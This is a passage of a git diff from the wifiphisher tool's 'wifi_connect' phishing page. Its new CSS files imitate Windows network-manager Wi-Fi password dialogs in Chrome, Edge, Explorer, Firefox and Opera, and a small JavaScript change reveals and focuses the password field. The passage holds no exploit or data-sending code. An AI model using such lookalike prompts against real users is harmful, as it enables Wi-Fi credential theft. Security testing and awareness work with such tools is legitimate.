++  --opera-tile-text-color: #f0f0f0;
++
++  --opera-focus-outline-color: rgba(69, 176, 230, .48);
++
++  --opera-folder-background-color: #2a343d;
++
++  --opera-input-background-color: #2a343d;
++  --opera-input-border-color: #3e4852;
++  --opera-input-background-color-hover: #494c4f;
++  --opera-input-background-color-pressed: #262729;
++
++  --opera-button-disabled-background-color: #2a343d;
++  --opera-button-disabled-border-color: var(--opera-button-border-color);
++  --opera-button-disabled-font-color: #3e4852;
++
++  --opera-switch-color: #3d4042;
++  --opera-switch-color-hover: #494c4f;
++  --opera-switch-color-pressed: #3d4042;
++
++  --opera-pad-shadow: 0 10px 20px -8px rgba(0, 0, 0, 0.25);
++
++  --opera-button-background-color-hover: #3e4852;
++  --opera-button-background-color-pressed: #4d647a;
++
++  --opera-primary-button-font-color: var(--opera-font-color);
++  --opera-primary-button-border-color: #4993b8;
++
++  --opera-progress-bar-color: rgb(69, 176, 230);
++  --opera-progress-bar-secondary-color: rgb(120, 198, 237);
++  --opera-progress-background-color: rgb(43, 43, 43);
++}
++
++:root.gx,
++:host-context(html.gx) {
++
++  --opera-focus-outline-color: var(--opera-gx-secondary-color);
++
++  --opera-primary-button-font-color: var(--opera-gx-font-color);
++  --opera-primary-button-background-color: var(--opera-gx-color);
++  --opera-primary-button-background-color-hover: var(--opera-gx-color);
++  --opera-primary-button-border-color: var(--opera-secondary-color);
++}
++
++:root.bigger-tiles:not(.gx),
++:host-context(html.bigger-tiles:not(.gx)) {
++  --speeddial-tile-width: 188px;
++  --speeddial-tile-height: 120px;
++  --speeddial-tile-spacing: 24px;
++}
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/static/safari-offline.css b/wifiphisher/data/phishing-pages/wifi_connect/html/static/safari-offline.css
+new file mode 100644
+index 00000000..762f97dc
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/wifi_connect/html/static/safari-offline.css
+@@ -0,0 +1,73 @@
++/*
++    This file has a UTF-8 BOM in it so it can be included from a UTF-16 page
++    without specifying an explicit character set. When editing it, please be
++    sure to preserve the BOM (first three bytes of the file, EF BB BF).
++ */
++
++body {
++  background: rgb(246, 246, 246);
++  cursor: default;
++  display: -webkit-box;
++  text-align: center;
++  -webkit-box-align: center;
++  -webkit-box-pack: center;
++  -webkit-user-select: none;
++}
++
++a {
++  color: rgb(21, 126, 251);
++  text-decoration: none;
++}
++
++input {
++  font-size: 16px;
++}
++
++.content-container {
++  font-family:'-apple-system-font';
++  min-width: 320px;
++  max-width: 580px;
++  margin: 0 auto;
++  position: relative;
++  width: 50%;
++}
++
++.error-title {
++  font-size: 28px;
++  font-weight: 700;    
++  line-height: 34px;
++  margin: 0 auto;
++}
++
++.error-message, .suggestion-prompt {
++  font-size: 13px;
++  line-height: 18px;
++  padding: 0px 24px;
++}
++
++.suggestion-form {
++  display: inline-block;
++  margin: 5px;
++}
++
++.suggestion-form input {
++  margin: 0;
++  min-width: 146px;
++}
++
++.text-container {
++  color: rgb(133, 133, 133);
++  position: relative;
++  width: 100%;
++  word-wrap: break-word;
++}
++
++@media (prefers-dark-interface) {
++	body {
++	  background: rgb(30, 30 ,30);
++	}
++	
++	.error-message, .suggestion-prompt{
++	  color: rgb(110, 110, 110);
++	}
++}
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/static/style.css b/wifiphisher/data/phishing-pages/wifi_connect/html/static/style.css
+deleted file mode 100644
+index 336557bf..00000000
+--- a/wifiphisher/data/phishing-pages/wifi_connect/html/static/style.css
++++ /dev/null
+@@ -1,156 +0,0 @@
+-body {
+-    font-family: 'Open Sans', sans-serif;
+-    background-repeat: no-repeat;
+-    height: 100%;
+-}
+-.network-manager {
+-    border-left: 1px solid #777;
+-    border-top: 1px solid #777;
+-    width: 400px;
+-    background-color: #3d444c;
+-    color: white;
+-    position: absolute;
+-    right: 0;
+-    bottom: 0;
+-}
+-span {
+-    color: #ccc;
+-    font-size: 90%;
+-}
+-ul:not(.chrome-list) {
+-    list-style: none;
+-    padding: 0;
+-    margin: 0;
+-}
+-ul:not(.chrome-list) li {
+-    padding: 10px 10px 20px 10px;
+-    clear: both;
+-    cursor: pointer;
+-}
+-ul:not(.chrome-list) li:hover {
+-    background-color: #494f58;
+-}
+-strong {
+-    display: block;
+-    margin-bottom: 5px;
+-}
+-li.selected {
+-    background-color: #0769b7;
+-}
+-input[type=checkbox] {
+-    display: none;
+-}
+-button {
+-    border: 1px solid transparent;
+-    background-color: #3987c6;
+-    padding: 10px 40px;
+-    color: white;
+-    font-family: 'Open Sans', sans-serif;
+-    font-size: 90%;
+-    cursor: pointer;
+-}
+-div.disconnected:after {
+-    content: "";
+-    display: table;
+-    clear: both;
+-}
+-button:hover {
+-    border: 1px solid white;
+-}
+-button.connect {
+-    float: right;
+-    clear: both;
+-}
+-button.authenticate, button.cancel {
+-    width: 155px;
+-    display: inline-block;
+-    margin-top: 10px;
+-    padding: 5px 30px;
+-}
+-button:hover {
+-}
+-.disconnected {
+-    display: block;
+-}
+-.connected {
+-    display: none;
+-}
+-div.check {
+-    width: 14px;
+-    height: 14px;
+-    border: 1px solid black;
+-    background-color: white;
+-    margin: 9px 5px 0 2px;
+-    display: inline-block;
+-    position: relative;
+-    top: 3px;
+-}
+-input[type=checkbox] + label div.check:after {
+-    font-family: 'Open Sans', sans-serif;
+-    content: '✓'; 
+-    color: black;
+-    position: absolute;
+-    left: 2px;
+-    top: -3px;
+-    display: block;
+-    width: 14px;
+-    height: 14px;
+-}
+-input[type=password] {
+-    border: 0px solid black;
+-    display: block;
+-    width: 100%;
+-    height: 20px;
+-    margin: 2px 0;
+-}
+-label {
+-    font-size: 90%;
+-    display: block;
+-}
+-a {
+-    color: #3987c6;
+-    text-decoration: none;
+-    padding: 10px;
+-    display: block;
+-}
+-div.content {
+-    width: 330px;
+-    margin-left: 43px;
+-    font-size: 90%;
+-}
+-div.wifi.icon {
+-    position: relative;
+-    width: 25px;
+-    height: 25px;
+-    float: left;
+-}
+-div.wifi.icon div.dot {
+-    position: absolute;
+-    right: 0;
+-    bottom: 0;
+-    width: 0;
+-    height: 0;
+-    border: 3px solid white;
+-    border-radius: 4px;
+-}
+-div.wifi.icon div.small {
+-    border: 2px solid white;
+-    border-radius: 50px;
+-    border-top-right-radius: 0px;
+-    border-bottom-right-radius: 0px;
+-    border-bottom-left-radius: 0px;
+-    border-right: 0;
+-    border-bottom: 0;
+-}
+-div.wifi.icon div.dot2 {
+-    width: 10px;
+-    height: 10px;
+-}
+-div.wifi.icon div.dot3 {
+-    width: 15px;
+-    height: 15px;
+-}
+-div.wifi.icon div.dot4 {
+-    width: 20px;
+-    height: 20px;
+-}
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/static/ufo.png b/wifiphisher/data/phishing-pages/wifi_connect/html/static/ufo.png
+new file mode 100644
+index 00000000..88d61ed0
+Binary files /dev/null and b/wifiphisher/data/phishing-pages/wifi_connect/html/static/ufo.png differ
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/static/win-behavior.js b/wifiphisher/data/phishing-pages/wifi_connect/html/static/win-behavior.js
+index 82cdc32b..de80a4ae 100644
+--- a/wifiphisher/data/phishing-pages/wifi_connect/html/static/win-behavior.js
++++ b/wifiphisher/data/phishing-pages/wifi_connect/html/static/win-behavior.js
+@@ -1,5 +1,10 @@
+ document.getElementById('connect').onclick = function() {
+     document.getElementsByClassName('disconnected')[0].style.display = 'none';
+     document.getElementsByClassName('connected')[0].style.display = 'block';
++    document.getElementsByClassName('selected')[0].style.height = '220px';
++    document.getElementsByClassName('network-manager')[0].style.height = '300px';
+     document.getElementById('password').focus();
+ };
++
++
++
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/static/windows-network-manager-Chrome.css b/wifiphisher/data/phishing-pages/wifi_connect/html/static/windows-network-manager-Chrome.css
+new file mode 100644
+index 00000000..ec22b1d9
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/wifi_connect/html/static/windows-network-manager-Chrome.css
+@@ -0,0 +1,192 @@
++body {
++  font-family: 'Open Sans', sans-serif;
++  background-repeat: no-repeat;
++  height: 100%;
++}
++
++.network-manager {
++  border-left: 1px solid #777;
++  border-top: 1px solid #777;
++  width: 400px;
++  background-color: #3d444c;
++  color: white;
++  position: absolute;
++  right: 0;
++  bottom: 0;
++}
++
++span {
++  color: #ccc;
++  font-size: 90%;
++}
++
++ul:not(.chrome-list) {
++  list-style: none;
++  padding: 0;
++  margin: 0;
++}
++
++ul:not(.chrome-list) li {
++  padding: 10px 10px 20px 10px;
++  clear: both;
++  cursor: pointer;
++}
++
++ul:not(.chrome-list) li:hover {
++  background-color: #494f58;
++}
++
++strong {
++  display: block;
++  margin-bottom: 5px;
++}
++
++li.selected {
++  background-color: #0769b7;
++}
++
++input[type=checkbox] {
++  display: none;
++}
++
++button {
++  border: 1px solid transparent;
++  background-color: #3987c6;
++  padding: 10px 40px;
++  color: white;
++  font-family: 'Open Sans', sans-serif;
++  font-size: 90%;
++  cursor: pointer;
++}
++
++div.disconnected:after {
++  content: "";
++  display: table;
++  clear: both;
++}
++
++button:hover {
++  border: 1px solid white;
++}
++
++button.connect {
++  float: right;
++  clear: both;
++}
++
++button.authenticate, button.cancel {
++  width: 155px;
++  display: inline-block;
++  margin-top: 10px;
++  padding: 5px 30px;
++}
++
++button:hover {
++}
++
++.disconnected {
++  display: block;
++}
++
++.connected {
++  display: none;
++}
++
++div.check {
++  width: 14px;
++  height: 14px;
++  border: 1px solid black;
++  background-color: white;
++  margin: 9px 5px 0 2px;
++  display: inline-block;
++  position: relative;
++  top: 3px;
++}
++
++input[type=checkbox] + label div.check:after {
++  font-family: 'Open Sans', sans-serif;
++  content: '✓'; 
++  color: black;
++  position: absolute;
++  left: 2px;
++  top: -3px;
++  display: block;
++  width: 14px;
++  height: 14px;
++}
++
++input[type=text] {
++  border: 0px solid black;
++  display: block;
++  width: 100%;
++  height: 20px;
++  margin: 2px 0;
++}
++
++input[type=password] {
++  border: 0px solid black;
++  display: block;
++  width: 100%;
++  height: 20px;
++  margin: 2px 0;
++}
++
++label {
++  font-size: 90%;
++  display: block;
++}
++
++a {
++  color: #3987c6;
++  text-decoration: none;
++  padding: 10px;
++  display: block;
++}
++
++div.content {
++  width: 330px;
++  margin-left: 43px;
++  font-size: 90%;
++}
++
++div.wifi.icon {
++  position: relative;
++  width: 25px;
++  height: 25px;
++  float: left;
++}
++
++div.wifi.icon div.dot {
++  position: absolute;
++  right: 0;
++  bottom: 0;
++  width: 0;
++  height: 0;
++  border: 3px solid white;
++  border-radius: 4px;
++}
++
++div.wifi.icon div.small {
++  border: 2px solid white;
++  border-radius: 50px;
++  border-top-right-radius: 0px;
++  border-bottom-right-radius: 0px;
++  border-bottom-left-radius: 0px;
++  border-right: 0;
++  border-bottom: 0;
++}
++
++div.wifi.icon div.dot2 {
++  width: 10px;
++  height: 10px;
++}
++
++div.wifi.icon div.dot3 {
++  width: 15px;
++  height: 15px;
++}
++
++div.wifi.icon div.dot4 {
++  width: 20px;
++  height: 20px;
++}
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/static/windows-network-manager-Edge.css b/wifiphisher/data/phishing-pages/wifi_connect/html/static/windows-network-manager-Edge.css
+new file mode 100644
+index 00000000..ebcbeb7b
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/wifi_connect/html/static/windows-network-manager-Edge.css
+@@ -0,0 +1,235 @@
++body {
++  font-family: 'Open Sans', sans-serif;
++  background-repeat: no-repeat;
++  height: 100%;
++}
++
++.network-manager {
++  border-left: 1px solid #777;
++  border-top: 1px solid #777;
++  width: 400px;
++  background-color: #333;
++  color: white;
++  position: absolute;
++  right: 0;
++  bottom: 0;
++  font-size: 125%;
++}
++
++span {
++  color: #ccc;
++  font-size: 90%;
++}
++
++ul:not(.chrome-list) {
++  padding: 0;
++  margin: 0;
++}
++
++ul:not(.chrome-list) li {
++  padding: 10px 10px 20px 10px;
++  clear: both;
++  cursor: pointer;
++}
++
++ul:not(.chrome-list) li:hover {
++  background-color: #494f58;
++}
++
++strong {
++  display: block;
++  margin-bottom: 5px;
++}
++
++li.selected {
++  background-color: #0769b7;
++  margin-bottom: 50px;
++  height: 100px;
++}
++
++input[type=checkbox] {
++  display: none;
++}
++
++button {
++  border: 1px solid transparent;
++  background-color: #3987c6;
++  padding-top: 10px;
++  padding-bottom:30px;
++  padding-right: 40px;
++  padding-left:40px;
++  color: white;
++  font-family: 'Open Sans', sans-serif;
++  font-size: 90%;
++  cursor: pointer;
++}
++
++div.disconnected:after {
++  content: "";
++  display: table;
++  clear: both;
++}
++
++button:hover {
++  border: 1px solid white;
++}
++
++button.connect {
++  clear: both;
++  position: absolute;
++  bottom: 45px;
++  right: 10px;
++  margin-bottom: 15px;
++}
++
++button.authenticate{
++  width: 155px;
++  display: inline-block;
++  margin-top: 10px;
++  padding-top: 10px;
++  padding-bottom: 30px;
++  padding-right: 40px;
++  padding-left:40px;
++  margin-left: 100px;
++  position: absolute;
++  right: 195px;
++}
++
++button.cancel {
++  width: 155px;
++  display: inline-block;
++  margin-top: 10px;
++  padding-top: 10px;
++  padding-bottom: 30px;
++  padding-right: 40px;
++  padding-left:40px;
++  margin-left: 165px;
++}
++
++button:hover {
++}
++
++.disconnected {
++  display: block;
++  height: 70px;
++}
++
++.connected {
++  display: none;
++  padding-right: 30px;
++  position : absolute;
++}
++
++div.check {
++  width: 14px;
++  height: 14px;
++  border: 1px solid black;
++  background-color: white;
++  margin: 9px 5px 0 2px;
++  display: inline-block;
++  position: relative;
++  top: 3px;
++}
++
++input[type=checkbox] + label div.check:after {
++  font-family: 'Open Sans', sans-serif;
++  content: '✓'; 
++  color: black;
++  position: absolute;
++  left: 2px;
++  top: -3px;
++  display: block;
++  width: 14px;
++  height: 14px;
++}
++
++input[type=text] {
++  border: 0px solid black;
++  display: block;
++  width: 100%;
++  height: 20px;
++  margin: 2px 0;
++}
++
++input[type=password] {
++  border: 0px solid black;
++  display: block;
++  width: 100%;
++  height: 20px;
++  margin: 2px 0;
++}
++
++label {
++  font-size: 90%;
++  display: block;
++}
++
++a {
++  color: #3987c6;
++  text-decoration: none;
++  padding: 10px;
++  display: block;
++}
++
++div.content {
++  width: 330px;
++  margin-left: 43px;
++  font-size: 115%;
++}
++
++div.wifi.icon {
++  position: relative;
++  width: 25px;
++  height: 25px;
++  float: left;
++}
++
++div.wifi.icon div.dot {
++  position: absolute;
++  right: 0;
++  bottom: 0;
++  width: 0;
++  height: 0;
++  border: 3px solid white;
++  border-radius: 4px;
++}
++
++div.wifi.icon div.small {
++  border: 2px solid white;
++  border-radius: 50px;
++  border-top-right-radius: 0px;
++  border-bottom-right-radius: 0px;
++  border-bottom-left-radius: 0px;
++  border-right: 0;
++  border-bottom: 0;
++}
++
++div.wifi.icon div.dot2 {
++  width: 10px;
++  height: 10px;
++}
++
++div.wifi.icon div.dot3 {
++  width: 15px;
++  height: 15px;
++}
++
++div.wifi.icon div.dot4 {
++  width: 20px;
++  height: 20px;
++}
++
++.content {
++  margin: auto;
++     margin-left: auto;
++  max-width: 600px;
++  z-index: 2;
++  padding-top: 5px;
++  padding-bottom: 20px;
++}
++
++.networksettings {
++  position: absolute;
++  bottom: 5px
++}
++
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/static/windows-network-manager-Explorer.css b/wifiphisher/data/phishing-pages/wifi_connect/html/static/windows-network-manager-Explorer.css
+new file mode 100644
+index 00000000..5861670a
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/wifi_connect/html/static/windows-network-manager-Explorer.css
+@@ -0,0 +1,265 @@
++.network-manager {
++  border-left: 1px solid #777;
++  border-top: 1px solid #777;
++  width: 400px;
++  background-color: #333;
++  color: white;
++  position: absolute;
++  right: 0;
++  bottom: 0;
++  font-size: 95%;
++  font-family: 'Open Sans', sans-serif;
++  background-repeat: no-repeat;
++}
++
++span {
++  color: #ccc;
++  font-size: 90%;
++}
++
++ul.firest {
++  list-style: none;
++  padding: 0;
++  margin: 0;
++}
++
++li.selected {
++  padding: 10px 10px 20px 10px;
++  clear: both;
++  cursor: pointer;
++}
++
++.firest li:hover {
++  background-color: #494f58;
++}
++
++strong.content {
++  display: block;
++  margin-bottom: 5px;
++}
++
++li.selected {
++  background-color: #0769b7;
++  margin-bottom: 50px;
++  height: 100px;
++}
++
++input[type=checkbox] {
++  display: none;
++}
++
++button.firest {
++  border: 1px solid transparent;
++  background-color: #3987c6;
++  padding-top: 10px;
++  padding-bottom:25px;
++  padding-right: 40px;
++  padding-left:40px;
++  color: white;
++  font-family: 'Open Sans', sans-serif;
++  font-size: 90%;
++  cursor: pointer;
++}
++
++div.disconnected:after {
++  content: "";
++  display: table;
++  clear: both;
++}
++
++button:hover {
++  border: 1px solid white;
++}
++
++button.connect {
++  clear: both;
++  position: absolute;
++  bottom: 45px;
++  right: 10px;
++  margin-bottom: 15px;
++  border: 1px solid transparent;
++  background-color: #3987c6;
++  padding: 10px 40px;
++  color: white;
++  font-family: 'Open Sans', sans-serif;
++  font-size: 90%;
++  cursor: pointer;
++}
++
++button.authenticate {
++  width: 155px;
++  display: inline-block;
++  margin-top: 10px;
++  margin-left: 100px;
++  position: absolute;
++  right: 192px;
++  border: 1px solid transparent;
++  background-color: #3987c6;
++  padding: 10px 40px;
++  color: white;
++  font-family: 'Open Sans', sans-serif;
++  font-size: 90%;
++  cursor: pointer;
++  bottom: -75px;
++}
++
++button.cancel {
++  width: 155px;
++  display: inline-block;
++  margin-top: 10px;
++  margin-right: 20px;
++  border: 1px solid transparent;
++  background-color: #3987c6;
++  padding: 10px 40px;
++  color: white;
++  font-family: 'Open Sans', sans-serif;
++  font-size: 90%;
++  cursor: pointer;
++  margin-bottom: 5px;
++  position: absolute;
++  right: 10px;
++  bottom: -80px;
++}
++
++button:hover {
++}
++
++.disconnected {
++  display: block;
++  height: 70px;
++}
++
++.connected {
++  display: none;
++  padding-top: 10px;
++  padding-right: 30px;
++  position : absolute;
++}
++
++div.check {
++  width: 14px;
++  height: 14px;
++  border: 1px solid black;
++  background-color: white;
++  position: relative;
++  top: 19px;
++  right: 20px;
++}
++
++input[type=checkbox] + label div.check:after {
++  font-family: 'Open Sans', sans-serif;
++  content: '✓'; 
++  color: black;
++  position: absolute;
++  left: 2px;
++  top: -3px;
++  display: block;
++  width: 14px;
++  height: 14px;
++}
++
++input[type=text] {
++  border: 0px solid black;
++  display: block;
++  width: 100%;
++  height: 20px;
++  margin: 2px 0;
++}
++
++input[type=password] {
++  border: 0px solid black;
++  display: block;
++  width: 100%;
++  height: 20px;
++  margin: 2px 0;
++}
++
++label.content {
++  font-size: 90%;
++  display: block;
++}
++
++a.network-manager {
++  color: #3987c6;
++  text-decoration: none;
++  padding: 10px;
++  display: block;
++}
++
++div.content {
++  width: 330px;
++  margin-left: 43px;
++  font-size: 105%;
++}
++
++div.wifi.icon {
++  position: relative;
++  width: 25px;
++  height: 25px;
++  float: left;
++}
++
++div.wifi.icon div.dot {
++  position: absolute;
++  right: 0;
++  bottom: 0;
++  width: 0;
++  height: 0;
++  border: 3px solid white;
++  border-radius: 4px;
++}
++
++div.wifi.icon div.small {
++  border: 2px solid white;
++  border-radius: 50px;
++  border-top-right-radius: 0px;
++  border-bottom-right-radius: 0px;
++  border-bottom-left-radius: 0px;
++  border-right: 0;
++  border-bottom: 0;
++}
++
++div.wifi.icon div.dot2 {
++  width: 10px;
++  height: 10px;
++}
++
++div.wifi.icon div.dot3 {
++  width: 15px;
++  height: 15px;
++}
++
++div.wifi.icon div.dot4 {
++  width: 20px;
++  height: 20px;
++}
++
++.content {
++  margin: auto;
++    margin-left: auto;
++  max-width: 600px;
++  z-index: 2;
++  padding-top: 5px;
++  padding-bottom: 20px;
++}
++
++.networksettings {
++  position: absolute;
++  bottom: 12px;
++  color: #0769b7;
++  font-size: 125%;
++  text-decoration: none;
++  margin-left: 14px;
++}
++
++#networklabel {
++  position: absolute;
++  bottom: 110px;
++  right: 155px;
++}
++
++.sharecheck {
++  position:absolute;
++  right: 85px;
++  bottom: -25px;
++}
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/static/windows-network-manager-Firefox.css b/wifiphisher/data/phishing-pages/wifi_connect/html/static/windows-network-manager-Firefox.css
+new file mode 100644
+index 00000000..e74683ab
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/wifi_connect/html/static/windows-network-manager-Firefox.css
+@@ -0,0 +1,263 @@
++.network-manager {
++  border-left: 1px solid #777;
++  border-top: 1px solid #777;
++  width: 400px;
++  background-color: #333;
++  color: white;
++  position: absolute;
++  right: 0;
++  bottom: 0;
++  font-size: 90%;
++  font-family: 'Open Sans', sans-serif;
++  background-repeat: no-repeat;
++  height: 180px;
++}
++
++span {
++  color: #ccc;
++  font-size: 90%;
++}
++
++ul.firest {
++  list-style: none;
++  padding: 0;
++  margin: 0;
++}
++
++li.selected {
++  padding: 10px 10px 20px 10px;
++  clear: both;
++  cursor: pointer;
++}
++
++.firest li:hover {
++  background-color: #494f58;
++}
++
++strong.content {
++  display: block;
++  margin-bottom: 5px;
++}
++
++li.selected {
++  background-color: #0769b7;
++  margin-bottom: 50px;
++  height: 100px;
++}
++
++input[type=checkbox] {
++  display: none;
++}
++
++button.firest {
++  border: 1px solid transparent;
++  background-color: #3987c6;
++  padding-top: 10px;
++  padding-bottom:25px;
++  padding-right: 40px;
++  padding-left:40px;
++  color: white;
++  font-family: 'Open Sans', sans-serif;
++  font-size: 90%;
++  cursor: pointer;
++}
++
++div.disconnected:after {
++  content: "";
++  display: table;
++  clear: both;
++}
++
++button:hover {
++  border: 1px solid white;
++}
++
++button.connect {
++  clear: both;
++  position: absolute;
++  bottom: 45px;
++  right: 10px;
++  margin-bottom: 15px;
++  border: 1px solid transparent;
++  background-color: #3987c6;
++  padding: 10px 40px;
++  color: white;
++  font-family: 'Open Sans', sans-serif;
++  font-size: 90%;
++  cursor: pointer;
++}
++
++button.authenticate{
++  width: 155px;
++  display: inline-block;
++  margin-top: 10px;
++  margin-left: 100px;
++  position: absolute;
++  right: 195px;
++  border: 1px solid transparent;
++  background-color: #3987c6;
++  padding: 10px 40px;
++  color: white;
++  font-family: 'Open Sans', sans-serif;
++  font-size: 90%;
++  cursor: pointer;
++  bottom: 5px;
++}
++
++button.cancel {
++  width: 155px;
++  display: inline-block;
++  margin-top: 10px;
++  margin-left: 165px;
++  border: 1px solid transparent;
++  background-color: #3987c6;
++  padding: 10px 40px;
++  color: white;
++  font-family: 'Open Sans', sans-serif;
++  font-size: 90%;
++  cursor: pointer;
++  margin-bottom: 5px;
++}
++
++button:hover {
++}
++
++.disconnected {
++  display: block;
++  height: 70px;
++}
++
++.connected {
++  display: none;
++  padding-top: 10px;
++  padding-right: 30px;
++  position : absolute;
++}
++
++div.check {
++  width: 14px;
++  height: 14px;
++  border: 1px solid black;
++  background-color: white;
++  position: relative;
++  top: 19px;
++  right: 20px;
++}
++
++input[type=checkbox] + label div.check:after {
++  font-family: 'Open Sans', sans-serif;
++  content: '✓'; 
++  color: black;
++  position: absolute;
++  left: 2px;
++  top: -3px;
++  display: block;
++  width: 14px;
++  height: 14px;
++}
++
++input[type=text] {
++  border: 0px solid black;
++  display: block;
++  width: 100%;
++  height: 20px;
++  margin: 2px 0;
++}
++
++input[type=password] {
++  border: 0px solid black;
++  display: block;
++  width: 100%;
++  height: 20px;
++  margin: 2px 0;
++}
++
++label.content {
++  font-size: 90%;
++  display: block;
++}
++
++a.network-manager {
++  color: #3987c6;
++  text-decoration: none;
++  padding: 10px;
++  display: block;
++}
++
++div.content {
++  width: 330px;
++  margin-left: 43px;
++  font-size: 115%;
++}
++
++div.wifi.icon {
++  position: relative;
++  width: 25px;
++  height: 25px;
++  float: left;
++}
++
++div.wifi.icon div.dot {
++  position: absolute;
++  right: 0;
++  bottom: 0;
++  width: 0;
++  height: 0;
++  border: 3px solid white;
++  border-radius: 4px;
++}
++
++div.wifi.icon div.small {
++  border: 2px solid white;
++  border-radius: 50px;
++  border-top-right-radius: 0px;
++  border-bottom-right-radius: 0px;
++  border-bottom-left-radius: 0px;
++  border-right: 0;
++  border-bottom: 0;
++}
++
++div.wifi.icon div.dot2 {
++  width: 10px;
++  height: 10px;
++}
++
++div.wifi.icon div.dot3 {
++  width: 15px;
++  height: 15px;
++}
++
++div.wifi.icon div.dot4 {
++  width: 20px;
++  height: 20px;
++}
++
++.content {
++  margin: auto;
++    margin-left: auto;
++  max-width: 600px;
++  z-index: 2;
++  padding-top: 5px;
++  padding-bottom: 20px;
++}
++
++.networksettings {
++  position: absolute;
++  bottom: 12px;
++  color: #0769b7;
++  font-size: 125%;
++  text-decoration: none;
++  margin-left: 14px;
++}
++
++#networklabel {
++  position: relative;
++  top: 2px;
++  left: 20px;
++}
++
++.sharecheck {
++  position: relative;
++  left: 20px;
++}
++
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/static/windows-network-manager-Opera.css b/wifiphisher/data/phishing-pages/wifi_connect/html/static/windows-network-manager-Opera.css
+new file mode 100644
+index 00000000..d7d2bfca
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/wifi_connect/html/static/windows-network-manager-Opera.css
+@@ -0,0 +1,233 @@
++body {
++  font-family: 'Open Sans', sans-serif;
++  background-repeat: no-repeat;
++  height: 100%;
++}
++
++.network-manager {
++  border-left: 1px solid #777;
++  border-top: 1px solid #777;
++  width: 400px;
++  background-color: #333;
++  color: white;
++  position: absolute;
++  right: 0;
++  bottom: 0;
++  font-size: 125%;
++}
++
++span {
++  color: #ccc;
++  font-size: 90%;
++}
++
++ul:not(.chrome-list) {
++  list-style: none;
++  padding: 0;
++  margin: 0;
++}
++
++ul:not(.chrome-list) li {
++  padding: 10px 10px 20px 10px;
++  clear: both;
++  cursor: pointer;
++}
++
++ul:not(.chrome-list) li:hover {
++  background-color: #494f58;
++}
++
++strong {
++  display: block;
++  margin-bottom: 5px;
++}
++
++li.selected {
++  background-color: #0769b7;
++  margin-bottom: 50px;
++}
++
++input[type=checkbox] {
++  display: none;
++}
++
++button {
++  border: 1px solid transparent;
++  background-color: #3987c6;
++  padding: 10px 40px;
++  color: white;
++  font-family: 'Open Sans', sans-serif;
++  font-size: 90%;
++  cursor: pointer;
++}
++
++div.disconnected:after {
++  content: "";
++  display: table;
++  clear: both;
++}
++
++button:hover {
++  border: 1px solid white;
++}
++
++button.connect {
++  clear: both;
++  position: absolute;
++  bottom: 45px;
++  right: 10px;
++  margin-bottom: 15px;
++}
++
++button.authenticate {
++  width: 155px;
++  display: inline-block;
++  margin-top: 10px;
++  padding: 5px 30px;
++  margin-left: 100px;
++  position: absolute;
++  right: 195px;
++}
++
++button.cancel {
++  width: 155px;
++  display: inline-block;
++  margin-top: 10px;
++  padding: 5px 30px;
++  margin-left: 165px;
++}
++
++button:hover {
++}
++
++.disconnected {
++  display: block;
++  height: 70px;
++}
++
++.connected {
++  display: none;
++  padding-top: 30px;
++  padding-right: 30px;
++  position : absolute;
++}
++
++div.check {
++  width: 14px;
++  height: 14px;
++  border: 1px solid black;
++  background-color: white;
++  margin: 9px 5px 0 2px;
++  display: inline-block;
++  position: relative;
++  top: 3px;
++}
++
++input[type=checkbox] + label div.check:after {
++  font-family: 'Open Sans', sans-serif;
++  content: '✓'; 
++  color: black;
++  position: absolute;
++  left: 2px;
++  top: -3px;
++  display: block;
++  width: 14px;
++  height: 14px;
++}
++
++input[type=text] {
++  border: 0px solid black;
++  display: block;
++  width: 100%;
++  height: 20px;
++  margin: 2px 0;
++}
++
++input[type=password] {
++  border: 0px solid black;
++  display: block;
++  width: 100%;
++  height: 20px;
++  margin: 2px 0;
++}
++
++label {
++  font-size: 90%;
++  display: block;
++}
++
++a {
++  color: #3987c6;
++  text-decoration: none;
++  padding: 10px;
++  display: block;
++}
++
++div.content {
++  width: 330px;
++  margin-left: 43px;
++  font-size: 115%;
++}
++
++div.wifi.icon {
++  position: relative;
++  width: 25px;
++  height: 25px;
++  float: left;
++}
++
++div.wifi.icon div.dot {
++  position: absolute;
++  right: 0;
++  bottom: 0;
++  width: 0;
++  height: 0;
++  border: 3px solid white;
++  border-radius: 4px;
++}
++
++div.wifi.icon div.small {
++  border: 2px solid white;
++  border-radius: 50px;
++  border-top-right-radius: 0px;
++  border-bottom-right-radius: 0px;
++  border-bottom-left-radius: 0px;
++  border-right: 0;
++  border-bottom: 0;
++}
++
++div.wifi.icon div.dot2 {
++  width: 10px;
++  height: 10px;
++}
++
++div.wifi.icon div.dot3 {
++  width: 15px;
++  height: 15px;
++}
++
++div.wifi.icon div.dot4 {
++  width: 20px;
++  height: 20px;
++}
++
++.content {
++  margin: auto;
++     margin-left: auto;
++  max-width: 600px;
++  z-index: 2;
++  padding-top: 5px;
++  padding-bottom: 20px;
++}
++
++.networksettings {
++  position: absolute;
++  bottom: 5px
++}
++
++#networklabel {
++  position: absolute;
++  bottom: 110px;
++  right: 160px;
++}
++
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/style.css b/wifiphisher/data/phishing-pages/wifi_connect/html/style.css
+deleted file mode 100644
+index 336557bf..00000000
+--- a/wifiphisher/data/phishing-pages/wifi_connect/html/style.css
++++ /dev/null
+@@ -1,156 +0,0 @@
+-body {
+-    font-family: 'Open Sans', sans-serif;
+-    background-repeat: no-repeat;
+-    height: 100%;
+-}
+-.network-manager {
+-    border-left: 1px solid #777;
+-    border-top: 1px solid #777;
+-    width: 400px;
+-    background-color: #3d444c;
+-    color: white;
+-    position: absolute;
+-    right: 0;
+-    bottom: 0;
+-}
+-span {
+-    color: #ccc;
+-    font-size: 90%;
+-}
+-ul:not(.chrome-list) {
+-    list-style: none;
+-    padding: 0;
